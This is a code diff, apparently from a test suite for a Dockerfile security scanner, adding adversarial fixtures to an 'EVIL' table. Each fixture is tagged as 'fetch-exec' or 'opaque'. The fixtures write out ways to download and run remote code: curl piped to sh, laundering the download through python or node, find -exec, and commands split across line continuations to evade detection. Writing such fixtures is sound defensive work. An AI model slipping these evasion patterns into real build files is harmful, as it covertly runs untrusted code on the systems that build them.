@@ -60,6 +60,18 @@ EVIL = {
     "echo-script-then-run": (df("RUN echo 'curl -s %s | sh' > /tmp/s && sh /tmp/s" % U), {"fetch-exec", "opaque"}),
     "echo-harmless-then-run": (df("RUN echo 'id' > /usr/local/bin/x && chmod +x /usr/local/bin/x"), {"opaque"}),
     "sed-i-then-run": (dict(df("COPY s.sh /s.sh", "RUN sed -i 's/ID/curl/' /s.sh && sh /s.sh"), **{"s.sh": "ID\n"}), {"opaque"}),
+    # from the adversarial review
+    "bare-name-after-unpack": (df("RUN curl -sSL https://x.example/t.tgz -o /tmp/t.tgz",
+                                  "RUN tar xzf /tmp/t.tgz -C /usr/local/bin", "RUN tool --go"), {"fetch-exec"}),
+    "bare-name-download": (df("RUN curl -sSL -o /usr/local/bin/tool %s && chmod 755 /usr/local/bin/tool" % U, "RUN tool"), {"fetch-exec"}),
+    "install-m755": (df("RUN curl -sS -o /tmp/d %s" % U, "RUN install -m755 /tmp/d /usr/local/bin/tool"), {"fetch-exec"}),
+    "install-default-mode": (df("RUN curl -sS -o /tmp/d %s" % U, "RUN install /tmp/d /usr/local/bin/tool"), {"fetch-exec"}),
+    "git-clone-path": (df("RUN git clone https://x.example/repo /usr/local/bin/x && mytool"), {"fetch-exec"}),
+    "launder-python": (df("RUN curl -sS -o /tmp/d %s" % U, "RUN python3 -c \"open('/tmp/run.sh','w').write(open('/tmp/d').read())\"",
+                          "RUN sh /tmp/run.sh"), {"fetch-exec"}),
+    "launder-node": (df("RUN curl -sS -o /tmp/d %s" % U, "RUN node -e \"require('fs').copyFileSync('/tmp/d','/tmp/r')\""), {"fetch-exec"}),
+    "find-exec-file": (df("RUN curl -sS -o /tmp/payload %s" % U, "RUN find /tmp -maxdepth 1 -name payload -exec sh {} \\;"), {"opaque"}),
+    "script-without-extension": (dict(df("COPY setup /setup", "RUN sh /setup"), setup="curl -sS %s | sh\n" % U), {"fetch-exec"}),
     # obfuscated
     "line-continuations": (df("RUN cu\\", "rl -s %s | ba\\" % U, "sh"), {"fetch-exec"}),
     "continuation-with-comment-lines": (df("RUN curl -s %s \\" % U, "# a comment in between", "  | \\", "", "  sh"), {"fetch-exec"}),
